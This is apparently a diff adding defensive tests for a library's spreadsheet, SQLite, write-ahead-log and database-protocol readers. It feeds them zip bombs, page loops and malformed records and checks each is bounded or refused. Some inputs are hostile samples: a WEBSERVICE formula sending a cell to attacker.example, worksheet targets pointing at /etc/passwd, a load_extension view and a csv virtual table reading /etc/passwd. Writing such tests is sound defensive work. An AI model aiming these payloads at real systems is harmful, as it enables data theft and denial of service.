@@ -1,0 +1,536 @@
+namespace freemix.data
+
+// Directed attacks on the file formats: workbooks and SQLite. The database
+// images are made here, page by page, because no real program writes them.
+
+// ---------------------------------------------------------------- workbooks
+
+priv fn book_word(bytes: Vec<u8>) -> str { try { let _ = parse_xlsx(bytes)?; "read" } catch { e => XlsxError.message(e) } }
+
+priv fn ods_word(rows: str) -> str {
+    let head = "<office:document-content><office:body><office:spreadsheet><table:table table:name=\"S\">"
+    let book = make_zip([ZipTestEntry { name: "content.xml", data: str_bytes("${head}${rows}</table:table></office:spreadsheet></office:body></office:document-content>"), deflated: false }])
+    try { let _ = parse_ods(book)?; "read" } catch { e => OdsError.message(e) }
+}
+
+/// A workbook with this sheet and these shared strings, and any other parts.
+priv fn book_of(sheet: str, shared: str, target: str = "worksheets/s.xml", more: Vec<ZipTestEntry> = []) -> Vec<u8> {
+    let parts: Vec<ZipTestEntry> = [
+        ZipTestEntry { name: "xl/workbook.xml", data: str_bytes("<workbook><sheets><sheet name=\"S\" r:id=\"r\"/></sheets></workbook>"), deflated: true }
+        ZipTestEntry { name: "xl/_rels/workbook.xml.rels", data: str_bytes("<Relationships><Relationship Id=\"r\" Target=\"${target}\" TargetMode=\"External\"/></Relationships>"), deflated: true }
+        ZipTestEntry { name: "xl/sharedStrings.xml", data: str_bytes("<sst>${shared}</sst>"), deflated: false }
+        ZipTestEntry { name: "xl/styles.xml", data: str_bytes("<styleSheet><cellXfs><xf numFmtId=\"0\"/><xf numFmtId=\"14\"/></cellXfs></styleSheet>"), deflated: true }
+        ZipTestEntry { name: "xl/worksheets/s.xml", data: str_bytes("<worksheet><sheetData>${sheet}</sheetData></worksheet>"), deflated: false }
+    ]
+    for part in more { parts.push(ZipTestEntry { name: part.name.clone(), data: part.data.clone(), deflated: part.deflated }) }
+    make_zip(parts)
+}
+
+test "hostile: packages that overlap, repeat, nest or lie about sizes inflate no more than they may" {
+    let m = HzMeter { state: 1 }
+    // Many entries over the same bytes: what counts is the sum they declare.
+    let one = make_zip([ZipTestEntry { name: "a", data: str_bytes("x".repeat(1_000_000)), deflated: true }])
+    let at = std.bytes.load_u32_le(one.view_of(), one.len() - 6).to_u64()
+    let entry = one[at..one.len() - 22].to_vec()
+    for (copies, want) in [(67u64, "read"), (68, "the zip package inflates past 67108864 bytes or expands suspiciously"), (4_096, "the zip package inflates past 67108864 bytes or expands suspiciously")] {
+        let over = one[0..at].to_vec()
+        for _ in 0..copies { over.push_bytes(entry.view_of()) }
+        let end = one[one.len() - 22..one.len()].to_vec()
+        for k in 0..2 { end[8 + k] = ((copies >> (8 * k)) & 255).to_u8(); end[10 + k] = end[8 + k] }
+        let size = copies * entry.len()
+        for k in 0..4 { end[12 + k] = ((size >> (8 * k)) & 255).to_u8() }
+        over.push_bytes(end.view_of())
+        hz_begin(mut m)
+        let got = try { let _ = open_zip(over)?.read_entry("a", MIB)?; "read" } catch { e => ZipError.message(e) }
+        bomb_end(mut m, "overlapping ${copies}", got, want, 8 * MIB)
+    }
+    // A package inside a package stays closed bytes, also when it is the sheet.
+    let inner = book_of("<row><c><v>1</v></c></row>", "")
+    let nested = book_of("", "", "worksheets/in.xlsx", [ZipTestEntry { name: "xl/worksheets/in.xlsx", data: inner, deflated: true }])
+    hz_begin(mut m)
+    let got = book_word(nested)
+    bomb_end(mut m, "nested", got, "xl/worksheets/in.xlsx is not valid XML: input is not valid UTF-8 at line 1, column 1", MIB)
+    hz_begin(mut m)
+    let large = book_word(book_of("<row><c><v>${"0123456789abcdef".repeat(1_048_576)}</v></c></row>", ""))
+    bomb_end(mut m, "a part of 16 MB", large, "xl/worksheets/s.xml inflates past its bound", 256 * MIB)
+}
+
+test "hostile: a workbook's formulas and links are data, and its references are checked" {
+    let m = HzMeter { state: 1 }
+    let head = "<row r=\"1\"><c r=\"A1\" t=\"inlineStr\"><is><t>H</t></is></c><c r=\"B1\" t=\"inlineStr\"><is><t>I</t></is></c></row>"
+    let t = parse_xlsx(book_of("${head}<row r=\"2\"><c r=\"A2\"><f>WEBSERVICE(\"https://attacker.example/\"&amp;A1)</f><v>5</v></c><c r=\"B2\" t=\"str\"><f>'[1]S'!A1</f></c></row><row r=\"3\"><c r=\"A3\"><f>1+1</f></c><c r=\"B3\" t=\"str\"><f>1</f><v>kept</v></c></row>", ""
+        "worksheets/s.xml", [zip_text("xl/externalLinks/externalLink1.xml", "<externalLink><externalBook r:id=\"r1\"/></externalLink>")]))?
+    assert t.rows == [[DataValue.String("5"), DataValue.String("")], [DataValue.String(""), DataValue.String("kept")]]
+    for (target, want) in [
+        ("https://attacker.example/s.xml", "workbook has no xl/https:/attacker.example/s.xml")
+        ("file:///etc/passwd", "workbook has no xl/file:/etc/passwd")
+        ("/etc/passwd", "worksheet target /etc/passwd leaves the workbook")
+        ("../../etc/passwd", "worksheet target ../../etc/passwd leaves the workbook")
+        ("../customXml/item1.xml", "worksheet target ../customXml/item1.xml leaves the workbook")
+    ] { assert book_word(book_of("", "", target)) == want }
+    for (cell, want) in [
+        ("<c r=\"XFD1048576\"><v>1</v></c>", "worksheet names more than 256 columns")
+        ("<c r=\"XFE1\"><v>1</v></c>", "cell reference XFE1 is not A1-style")
+        ("<c r=\"A99999999999999999999\"><v>1</v></c>", "cell reference A99999999999999999999 is not A1-style")
+        ("<c r=\"é1\"><v>1</v></c>", "cell reference é1 is not A1-style")
+        ("<c r=\"A2\" t=\"s\"><v>1</v></c>", "shared string 1 is not in the table")
+        ("<c r=\"A2\" t=\"s\"><v>18446744073709551616</v></c>", "shared string 18446744073709551615 is not in the table")
+        ("<c r=\"A2\" t=\"s\"><v>-1</v></c>", "shared string 18446744073709551615 is not in the table")
+        ("<c r=\"A2\" t=\"s\"><v>0</v></c>", "read")
+        ("<c r=\"A2\" t=\"zz\"><v>0</v></c>", "cell type zz is not supported")
+    ] {
+        hz_begin(mut m)
+        let got = book_word(book_of("${head}<row r=\"2\">${cell}</row>", "<si><t>only</t></si>"))
+        bomb_end(mut m, cell, got, want, MIB)
+    }
+    for row in ["0", "50065", "1048576", "18446744073709551615", "18446744073709551616"] {
+        hz_begin(mut m)
+        let refused = book_word(book_of("${head}<row r=\"${row}\"><c><v>1</v></c></row>", "")) != "read"
+        hz_end(mut m, !refused, MIB)
+        assert refused
+    }
+    // An empty shared cell is blank, not the first string.
+    assert parse_xlsx(book_of("${head}<row><c><v>1</v></c><c t=\"s\"/></row>", "<si><t>only</t></si>"))?.rows == [[DataValue.String("1"), DataValue.String("")]]
+    // Dates past the calendar stay the number that was stored.
+    let dates: str = ""
+    for (i, serial) in [(2u64, "2958465"), (3, "2958466"), (4, "1e300"), (5, "-5"), (6, "NaN"), (7, "99999999999999999999")] { dates.push("<row r=\"${i}\"><c s=\"1\"><v>${serial}</v></c></row>") }
+    let read: Vec<DataValue> = []
+    for row in parse_xlsx(book_of("${head}${dates}", ""))?.rows { read.push(row[0].clone()) }
+    assert read == texts(["9999-12-31", "2958466", "1e300", "-5", "NaN", "99999999999999999999"])
+}
+
+test "hostile: a few bytes of a sheet cannot stand for gigabytes of table" {
+    let m = HzMeter { state: 1 }
+    let cells = "the sheet fills more than 4000000 cells"
+    let words = "the sheet's cells hold more than 67108864 bytes of text"
+    // One long string, shown again and again.
+    let shared = "<si><t>${"x".repeat(60_000)}</t></si>"
+    let book = book_of("<row>${"<c t=\"s\"><v>0</v></c>".repeat(200)}</row>".repeat(20), shared)
+    hz_begin(mut m)
+    let many = book_word(book)
+    bomb_end(mut m, "shared string", many, words, 256 * MIB)
+    // One value at the far end of each row.
+    let far = book_of("<row><c r=\"IV1\"><v>1</v></c></row>".repeat(50_000), "")
+    hz_begin(mut m)
+    let sparse = book_word(far)
+    bomb_end(mut m, "sparse rows", sparse, cells, 1_024 * MIB)
+    // 256 headers over rows of one cell.
+    let head: str = "<row>"
+    for i in 0..256 { head.push("<c><v>${i}</v></c>") }
+    let short = book_of("${head}</row>${"<row><c><v>1</v></c></row>".repeat(40_000)}", "")
+    hz_begin(mut m)
+    let wide = book_word(short)
+    bomb_end(mut m, "wide header", wide, cells, 512 * MIB)
+    // Repeats in a LibreOffice sheet.
+    let text = "<table:table-cell office:value-type=\"string\" table:number-columns-repeated=\"256\"><text:p>${"x".repeat(60_000)}</text:p></table:table-cell>"
+    for (name, rows, want) in [
+        ("rows and columns", "<table:table-row table:number-rows-repeated=\"50000\"><table:table-cell office:value=\"1\" table:number-columns-repeated=\"256\"/></table:table-row>", cells.clone())
+        ("long text", "<table:table-row table:number-rows-repeated=\"5\">${text}</table:table-row>", words.clone())
+        ("too many rows", "<table:table-row table:number-rows-repeated=\"50001\"><table:table-cell office:value=\"1\"/></table:table-row>", "table has more than 50000 rows")
+        ("largest number", "<table:table-row table:number-rows-repeated=\"18446744073709551615\"><table:table-cell office:value=\"1\"/></table:table-row>", "table has more than 50000 rows")
+        ("largest blank", "<table:table-row table:number-rows-repeated=\"18446744073709551615\"><table:table-cell table:number-columns-repeated=\"18446744073709551615\"/></table:table-row>".repeat(3), "table has no named columns")
+        ("too many columns", "<table:table-row><table:table-cell office:value=\"1\" table:number-columns-repeated=\"257\"/></table:table-row>", "table names more than 256 columns")
+        ("no repeat", "<table:table-row table:number-rows-repeated=\"0\"/>", "repeated row or column count `0` is invalid")
+        ("levels", "<table:table-row-group>".repeat(100_000), "content.xml is not valid XML: nesting exceeds depth 32 at line 1, column 754")
+    ] {
+        hz_begin(mut m)
+        let got = ods_word(rows)
+        bomb_end(mut m, name, got, want, 128 * MIB)
+    }
+    // Strings inside strings, and a large part under many levels.
+    hz_begin(mut m)
+    let nested = book_word(book_of("<row><c t=\"s\"><v>0</v></c></row>", "${"<si>".repeat(28)}${"<t>x</t>".repeat(200_000)}${"</si>".repeat(28)}"))
+    bomb_end(mut m, "nested strings", nested, "worksheet has no named columns", 512 * MIB)
+    hz_begin(mut m)
+    let table = ods_word("${"<table:table-row-group>".repeat(26)}${"<table:table-row/>".repeat(200_000)}${"</table:table-row-group>".repeat(26)}")
+    bomb_end(mut m, "nested groups", table, "table has no named columns", 512 * MIB)
+}
+
+// ---------------------------------------------------------------- SQLite
+
+priv fn put_varint(mut out: Vec<u8>, value: u64) {
+    let groups: Vec<u8> = [(value & 127).to_u8()]
+    let left = value >> 7
+    while left > 0 { groups.push((left & 127).to_u8() | 128); left = left >> 7 }
+    for i in 0..groups.len() { out.push(groups[groups.len() - 1 - i]) }
+}
+
+/// A record of texts and small whole numbers.
+priv fn lite_record(cells: Vec<DataValue>) -> Vec<u8> {
+    let kinds: Vec<u8> = []
+    let body: Vec<u8> = []
+    for cell in cells {
+        match cell {
+            .String(text) => { put_varint(mut kinds, text.len() * 2 + 13); body.push_bytes(std.bytes.of_str(text).view_of()) }
+            .Integer(n) => { kinds.push(4); body.push_u32_be(n.to_u32()) }
+            _ => kinds.push(0)
+        }
+    }
+    let out: Vec<u8> = []
+    put_varint(mut out, kinds.len() + (if kinds.len() < 127 { 1 } else { 2 }))
+    out.push_bytes(kinds.view_of())
+    out.push_bytes(body.view_of())
+    out
+}
+
+/// A cell of a leaf whose record fits in the page.
+priv fn lite_cell(id: u64, record: Vec<u8>) -> Vec<u8> {
+    let out: Vec<u8> = []
+    put_varint(mut out, record.len())
+    put_varint(mut out, id)
+    out.push_bytes(record.view_of())
+    out
+}
+
+/// A cell with `size` bytes, of which the page holds only what must be there.
+priv fn lite_long(id: u64, record: Vec<u8>, size: u64, page: u64, next: u32) -> Vec<u8> {
+    let least = (page - 12) * 32 / 255 - 23
+    let spread = least + (size - least) % (page - 4)
+    let local = if spread <= page - 35 { spread } else { least }
+    let out: Vec<u8> = []
+    put_varint(mut out, size)
+    put_varint(mut out, id)
+    for i in 0..local { out.push(if i < record.len() { record[i] } else { 'x' }) }
+    out.push_u32_be(next)
+    out
+}
+
+priv fn put_u16(mut db: Vec<u8>, at: u64, value: u64) { db[at] = (value >> 8).to_u8(); db[at + 1] = (value & 255).to_u8() }
+
+priv fn put_u32(mut db: Vec<u8>, at: u64, value: u64) { put_u16(mut db, at, value >> 16); put_u16(mut db, at + 2, value & 0xffff) }
+
+priv fn lite_new(page: u64, pages: u64) -> Vec<u8> {
+    let db: Vec<u8> = []
+    for _ in 0..page * pages { db.push(0) }
+    let magic = std.bytes.of_str(SQLITE_MAGIC)
+    for i in 0..16 { db[i] = magic.view_of()[i] }
+    put_u16(mut db, 16, if page == 65_536 { 1 } else { page })
+    put_u32(mut db, 24, 1)
+    put_u32(mut db, 28, pages)
+    put_u32(mut db, 56, 1)
+    put_u32(mut db, 92, 1)
+    db
+}
+
+/// Makes page `number` a leaf with these cells.
+priv fn lite_leaf(mut db: Vec<u8>, page: u64, number: u64, cells: Vec<Vec<u8>>) {
+    let start = (number - 1) * page
+    let head = if number == 1 { start + 100 } else { start }
+    db[head] = 13
+    put_u16(mut db, head + 3, cells.len())
+    let end = page
+    for i in 0..cells.len() {
+        end -= cells[i].len()
+        for k in 0..cells[i].len() { db[start + end + k] = cells[i][k] }
+        put_u16(mut db, head + 8 + i * 2, end)
+    }
+}
+
+/// Makes page `number` an index over these pages.
+priv fn lite_index(mut db: Vec<u8>, page: u64, number: u64, children: Vec<u64>) {
+    let start = (number - 1) * page
+    db[start] = 5
+    let count = children.len() - 1
+    put_u16(mut db, start + 3, count)
+    put_u32(mut db, start + 8, children[count])
+    for i in 0..count {
+        let cell = page - (i + 1) * 5
+        put_u16(mut db, start + 12 + i * 2, cell)
+        put_u32(mut db, start + cell, children[i])
+        db[start + cell + 4] = 1
+    }
+}
+
+priv fn lite_entry(id: u64, kind: str, name: str, root: i64, sql: str) -> Vec<u8> {
+    lite_cell(id, lite_record([.String(kind.clone()), .String(name.clone()), .String(name.clone()), .Integer(root), .String(sql.clone())]))
+}
+
+priv const LITE_SQL: str = "CREATE TABLE t(a, b)"
+
+/// `pages` pages where table `t` begins at page 2, which is left empty.
+priv fn lite_table(page: u64, pages: u64) -> Vec<u8> {
+    let db = lite_new(page, pages)
+    lite_leaf(mut db, page, 1, [lite_entry(1, "table", "t", 2, LITE_SQL)])
+    db
+}
+
+priv fn lite_word(db: Vec<u8>, query: SqliteQuery = SqliteQuery { table: "t", limit: 10_000 }) -> str {
+    try { let t = parse_sqlite(db, query)?; "read ${t.rows.len()}" } catch { e => "${e}".replace("SqliteError.", "") }
+}
+
+priv fn lite_end(mut m: HzMeter, name: str, got: str, want: str, allowed: u64) needs { std.test.Asserts } {
+    hz_end(mut m, got.starts_with("read"), allowed)
+    if got != want { std.test.fail_msg("${name}: `${got}`, not `${want}`") }
+}
+
+test "hostile: a view, a trigger or a virtual table under the wanted name is never run" {
+    let m = HzMeter { state: 1 }
+    let row = lite_cell(1, lite_record([.Integer(7), .String("x")]))
+    for (name, entries, want) in [
+        ("table", [lite_entry(1, "table", "t", 2, LITE_SQL)].to_vec(), "read 1")
+        ("view", [lite_entry(1, "view", "t", 0, "CREATE VIEW t AS SELECT load_extension('x')")].to_vec(), "Unsupported")
+        ("view with pages", [lite_entry(1, "view", "t", 2, "CREATE VIEW t(a) AS SELECT 1")].to_vec(), "Unsupported")
+        ("trigger", [lite_entry(1, "trigger", "t", 0, "CREATE TRIGGER t AFTER INSERT ON u BEGIN SELECT 1; END")].to_vec(), "NoTable")
+        ("index", [lite_entry(1, "index", "t", 2, "CREATE INDEX t ON u(a)")].to_vec(), "NoTable")
+        ("virtual table", [lite_entry(1, "table", "t", 0, "CREATE VIRTUAL TABLE t USING fts5(a, b)")].to_vec(), "Unsupported")
+        ("virtual table with pages", [lite_entry(1, "table", "t", 2, "CREATE /* x */ VIRTUAL TABLE t USING csv(filename='/etc/passwd', b)")].to_vec(), "Unsupported")
+        ("two of a name", [lite_entry(1, "table", "t", 2, LITE_SQL), lite_entry(2, "table", "T", 2, "CREATE TABLE T(c, d)")].to_vec(), "Malformed")
+        ("a trigger beside the table", [lite_entry(1, "table", "t", 2, LITE_SQL), lite_entry(2, "trigger", "t", 0, "CREATE TRIGGER t")].to_vec(), "read 1")
+        ("no text", [lite_entry(1, "table", "t", 2, "")].to_vec(), "Unsupported")
+        ("root past the end", [lite_entry(1, "table", "t", 99, LITE_SQL)].to_vec(), "Malformed")
+        ("a short record", [lite_cell(1, lite_record([.String("table"), .String("t")]))].to_vec(), "Malformed")
+    ] {
+        let db = lite_new(1_024, 2)
+        lite_leaf(mut db, 1_024, 1, entries)
+        lite_leaf(mut db, 1_024, 2, [row.clone()])
+        hz_begin(mut m)
+        let got = lite_word(db)
+        lite_end(mut m, name, got, want, MIB)
+    }
+}
+
+test "hostile: sqlite page loops, stray pointers and extreme sizes are refused" {
+    let m = HzMeter { state: 1 }
+    let row = lite_record([.Integer(7), .String("x")])
+    let bad = "Malformed"
+    // An index over itself, and two over each other.
+    for children in [[2u64, 2].to_vec(), [3u64, 2].to_vec(), [3u64, 3, 3].to_vec(), [0u64, 2].to_vec(), [4_294_967_295u64, 2].to_vec()] {
+        let db = lite_table(512, 4_096)
+        lite_index(mut db, 512, 2, children)
+        lite_index(mut db, 512, 3, [2, 2])
+        hz_begin(mut m)
+        let got = lite_word(db)
+        lite_end(mut m, "index ${children.len()} ${children[0]}", got, bad, 8 * MIB)
+    }
+    // The schema's own page as its table, and as an index page.
+    let own = lite_new(512, 2)
+    lite_leaf(mut own, 512, 1, [lite_entry(1, "table", "t", 1, LITE_SQL)])
+    assert lite_word(own) == "read 1"
+    // An overflow chain into itself, into its own leaf, to nothing and past the end.
+    for next in [3u32, 2, 0, 99_999] {
+        let db = lite_table(512, 4_096)
+        lite_leaf(mut db, 512, 2, [lite_long(1, row, 1_000_000, 512, next)])
+        put_u32(mut db, 1_024, 3)
+        hz_begin(mut m)
+        let got = lite_word(db)
+        lite_end(mut m, "overflow ${next}", got, bad, 4 * MIB)
+    }
+    // Sizes no record has.
+    for size in [std.u64.MAX, 1u64 << 63, MAX_SQLITE_ROW_BYTES + 1] {
+        let db = lite_table(512, 2)
+        let cell: Vec<u8> = []
+        // Nine bytes hold 64 bits, eight of seven each and one of eight.
+        for i in 0..8 { cell.push(((size >> (57 - 7 * i)) & 127).to_u8() | 128) }
+        cell.push((size & 255).to_u8())
+        cell.push(1)
+        lite_leaf(mut db, 512, 2, [cell])
+        hz_begin(mut m)
+        let got = lite_word(db)
+        lite_end(mut m, "size ${size}", got, "TooLarge", MIB)
+    }
+    // Pointers past the page, into the next one and at its last byte; a count past the page.
+    for (at, value) in [(520u64, 512u64), (520, 65_535), (520, 511), (520, 0), (515, 65_535), (515, 253)] {
+        let db = lite_table(512, 3)
+        lite_leaf(mut db, 512, 2, [lite_cell(1, row)])
+        put_u16(mut db, at, value)
+        hz_begin(mut m)
+        let refused = !lite_word(db).starts_with("read")
+        hz_end(mut m, !refused, MIB)
+        assert refused
+    }
+    // A record whose head is longer than itself, and one whose value is.
+    for record in [b"\x7f\x01".to_vec(), b"\xff\xff\xff\xff\xff\xff\xff\xff\xff".to_vec(), b"\x02\x7f".to_vec(), b"\x02\x0a".to_vec(), b"\0".to_vec(), b"\x0a\xff\xff\xff\xff\xff\xff\xff\xff\xff".to_vec()] {
+        let db = lite_table(512, 2)
+        lite_leaf(mut db, 512, 2, [lite_cell(1, record)])
+        assert lite_word(db) == bad
+    }
+    // Page sizes: none, too small, no power of two, more than the file, mostly reserved.
+    for (size, reserved, want) in [(0u64, 0u8, bad.clone()), (256, 0, bad.clone()), (513, 0, bad.clone()), (65_535, 0, bad.clone()), (1, 0, "Truncated"), (32_768, 0, "Truncated"), (512, 255, bad.clone()), (512, 33, bad.clone())] {
+        let db = lite_table(512, 4)
+        put_u16(mut db, 16, size)
+        db[20] = reserved
+        assert lite_word(db) == want
+    }
+    for page in [512u64, 65_536] {
+        let db = lite_table(page, 2)
+        lite_leaf(mut db, page, 2, [lite_cell(1, row)])
+        assert lite_word(db) == "read 1"
+    }
+}
+
+test "hostile: an sqlite file cannot show its bytes twice, or a default for ever" {
+    let m = HzMeter { state: 1 }
+    // Every pointer of every page names the same 60 KB cell; the filter keeps none.
+    let page: u64 = 65_536
+    let pages: u64 = 200
+    let db = lite_table(page, pages)
+    let children: Vec<u64> = []
+    let cell = lite_cell(1, lite_record([.Integer(1), .String("x".repeat(40_000))]))
+    for number in 3..=pages {
+        children.push(number)
+        lite_leaf(mut db, page, number, [cell.clone()])
+        let start = (number - 1) * page
+        for i in 1..10_000 { put_u16(mut db, start + 8 + i * 2, page - cell.len()) }
+        put_u16(mut db, start + 3, 10_000)
+    }
+    lite_index(mut db, page, 2, children)
+    let q = SqliteQuery { table: "t", limit: 10_000, filter: .Some(SqliteFilter { column: "a", equals: "2" }) }
+    hz_begin(mut m)
+    let got = lite_word(db, q)
+    lite_end(mut m, "one cell for all", got, "Malformed", 128 * MIB)
+    // Empty rows, as many as the pages have room for pointers.
+    for number in 3..=pages {
+        let start = (number - 1) * page
+        lite_leaf(mut db, page, number, [lite_cell(1, [1])])
+        for i in 1..32_000 { put_u16(mut db, start + 8 + i * 2, page - 3) }
+        put_u16(mut db, start + 3, 32_000)
+    }
+    hz_begin(mut m)
+    let small = lite_word(db, q)
+    lite_end(mut m, "empty cells", small, "Malformed", 512 * MIB)
+    // Two columns whose default is long, shown in every row that lacks them.
+    let long = lite_new(page, 3)
+    let sql = "CREATE TABLE t(a, b DEFAULT '${"x".repeat(50_000)}')"
+    lite_leaf(mut long, page, 1, [lite_entry(1, "table", "t", 2, sql)])
+    let rows: Vec<Vec<u8>> = []
+    for i in 0..5_000 { rows.push(lite_cell(i, lite_record([.Integer(1)]))) }
+    lite_leaf(mut long, page, 2, rows)
+    hz_begin(mut m)
+    let shown = lite_word(long)
+    lite_end(mut m, "default", shown, "TooLarge", 128 * MIB)
+    // Reading only the other column is fine.
+    assert lite_word(long, SqliteQuery { table: "t", columns: ["a"], limit: 10_000 }) == "read 5000"
+    // Many columns of one name, and a key that asks about that name among many words.
+    let columns: str = "CREATE TABLE t(a INT PRIMARY KEY"
+    for _ in 0..1_900 { columns.push(",a INTEGER") }
+    let table = "${columns},CHECK(${"a,".repeat(400_000)}1),PRIMARY KEY(a))"
+    hz_begin(mut m)
+    let read = (try sqlite_columns(table)).is_ok()
+    hz_end(mut m, read, 512 * MIB)
+    for text in ["(".repeat(1_000_000), ",".repeat(1_000_000), "CREATE TABLE t(${",".repeat(1_000_000)})", "'".repeat(1_000_001), "/*".repeat(500_000), "-".repeat(1_000_000), "CREATE TABLE t(${"a,".repeat(500_000)}b)", "[".repeat(1_000_000)] {
+        hz_begin(mut m)
+        let refused = (try sqlite_columns(text)).is_err()
+        hz_end(mut m, !refused, 512 * MIB)
+        assert refused
+    }
+}
+
+// ---------------------------------------------------------------- write-ahead log
+
+/// The log with its header sum, and those of its frames, made right again.
+priv fn wal_signed(log: Vec<u8>) -> Vec<u8> {
+    let out = log.clone()
+    let big = std.bytes.load_u32_be(out.view_of(), 0) & 1 == 1
+    let sum = SqliteSum { a: 0, b: 0 }
+    sqlite_sum(mut sum, out[0..24], big)
+    put_u32(mut out, 24, sum.a.to_u64())
+    put_u32(mut out, 28, sum.b.to_u64())
+    let at: u64 = 32
+    while at + 536 <= out.len() {
+        sqlite_sum(mut sum, out[at..at + 8], big)
+        sqlite_sum(mut sum, out[at + 24..at + 536], big)
+        put_u32(mut out, at + 16, sum.a.to_u64())
+        put_u32(mut out, at + 20, sum.b.to_u64())
+        at += 536
+    }
+    out
+}
+
+test "hostile: a log with wrong salts, sums, page numbers or sizes changes nothing it should not" {
+    let main = golden(GOLD_WALDB)
+    let log = golden(GOLD_WAL)
+    assert wal_signed(log) == log
+    let m = HzMeter { state: 1 }
+    let whole = sqlite_with_wal(main, log)?
+    // Wrong salt or sum: that frame and all after it do not count.
+    for (at, same) in [(12u64, true), (16, true), (24, true), (32 + 8, true), (32 + 16, true), (32 + 100, true), (32 + 536 + 8, false), (32 + 536 + 20, false)] {
+        let hurt = log.clone()
+        hurt[at] = hurt[at] ^ 1
+        hz_begin(mut m)
+        let got = sqlite_with_wal(main, hurt)?
+        hz_end(mut m, true, MIB)
+        assert (got == main) == same && got != whole
+    }
+    // Sums that are right over numbers that are wrong: page 0, a page past the
+    // end, an end past the size limit.
+    let zero = log.clone()
+    put_u32(mut zero, 32, 0)
+    assert (try sqlite_with_wal(main, wal_signed(zero))) == .Err(SqliteError.BadLog)
+    let far = log.clone()
+    put_u32(mut far, 32, 0xffff_ffff)
+    assert sqlite_with_wal(main, wal_signed(far))?.len() == whole.len()
+    for size in [0xffff_ffffu64, MAX_SQLITE_BYTES / 512 + 1] {
+        let grown = log.clone()
+        put_u32(mut grown, 32 + 536 + 4, size)
+        hz_begin(mut m)
+        let got = try sqlite_with_wal(main, wal_signed(grown))
+        hz_end(mut m, got.is_ok(), MIB)
+        assert got == .Err(SqliteError.TooLarge)
+    }
+    // The largest end that is allowed costs that much and no more.
+    let most = log.clone()
+    put_u32(mut most, 32 + 536 + 4, MAX_SQLITE_BYTES / 512)
+    let signed = wal_signed(most)
+    hz_begin(mut m)
+    let full = sqlite_with_wal(main, signed)?
+    hz_end(mut m, true, 128 * MIB)
+    assert full.len() == MAX_SQLITE_BYTES
+    for size in [0u64, 256, 513, 131_072, 0xffff_ffff] {
+        let odd = log.clone()
+        put_u32(mut odd, 8, size)
+        assert (try sqlite_with_wal(main, wal_signed(odd))) == .Err(SqliteError.BadLog)
+    }
+}
+
+test "hostile: 20000 damaged logs and small databases are read or refused" {
+    let m = HzMeter { state: 0x5eed_0721 }
+    let main = golden(GOLD_WALDB)
+    let log = golden(GOLD_WAL)
+    let q = SqliteQuery { table: "score" }
+    for round in 0..20_000u64 {
+        let base = main.clone()
+        let hurt = log.clone()
+        // Half of the logs carry sums that fit the damage, so that it is used.
+        if round % 4 == 0 { base = hz_bend(mut m, main.view_of()) } else { hurt = hz_bend(mut m, log.view_of()) }
+        if round % 2 == 0 && hurt.len() >= 32 { hurt = wal_signed(hurt) }
+        hz_begin(mut m)
+        let ok = try { let _ = parse_sqlite(sqlite_with_wal(base, hurt)?, q)?; true } catch { _ => false }
+        hz_end(mut m, ok, 256 * MIB)
+    }
+    hz_done(m, 2_000, 19_900)
+}
+
+// ---------------------------------------------------------------- database answers
+
+test "hostile: a database answer at the edge of its lengths is read or refused, and a flood of notices costs its length" {
+    let m = HzMeter { state: 1 }
+    let q = pg_query()
+    q.max_bytes = 4 * MIB
+    let flood = PgSession.new(q, false, PG_NONCE)
+    let notices: Vec<u8> = b"N\0\0\0\x04".to_vec()
+    while notices.len() < 4 * MIB { let again = notices.clone(); notices.push_bytes(again.view_of()) }
+    notices.truncate(4 * MIB)
+    hz_begin(mut m)
+    let taken = (try flood.feed(notices.view_of())).is_ok()
+    hz_end(mut m, taken, 64 * MIB)
+    assert taken && flood.table()? is .None
+    // Columns: 256 may come, 257 and none may not; a cell may not be longer than its row.
+    for (count, fine) in [(0u32, false), (1, true), (256, true), (257, false), (65_535, false)] {
+        let body: Vec<u8> = [(count >> 8).to_u8(), (count & 255).to_u8()]
+        for i in 0..count { body.push_bytes(std.bytes.of_str("c${i}\0").view_of()); for _ in 0..18 { body.push(0) } }
+        let s = PgSession.new(q, false, PG_NONCE)
+        assert (try pg_describe(mut s, body.view_of())).is_ok() == fine
+    }
+    let kinds: Vec<u32> = [25]
+    for (size, want) in [(b"\xff\xff\xff\xff", true), (b"\xff\xff\xff\xfe", false), (b"\x7f\xff\xff\xff", false), (b"\0\0\0\x02", false), (b"\0\0\0\x01", true)] {
+        let body: Vec<u8> = [0, 1]
+        body.push_bytes(size)
+        body.push('x')
+        assert (try pg_row(kinds, body.view_of())).is_ok() == want
+    }
+    let columns: Vec<MyColumn> = [MyColumn { kind: 253, binary: false }]
+    for body in [b"\xfe\xff\xff\xff\xff\xff\xff\xff\xffx".to_vec(), b"\xfd\xff\xff\xffx".to_vec(), b"\xfc\x02\0x".to_vec(), b"\xfc\x01".to_vec(), b"\x01xy".to_vec(), b"\xff".to_vec(), b"\xfb\xfb".to_vec()] {
+        assert (try my_row(columns, body.view_of())) is .Err(.Protocol)
+    }
+    assert my_row(columns, b"\xfc\x01\0x")? == [DataValue.String("x")]
+}
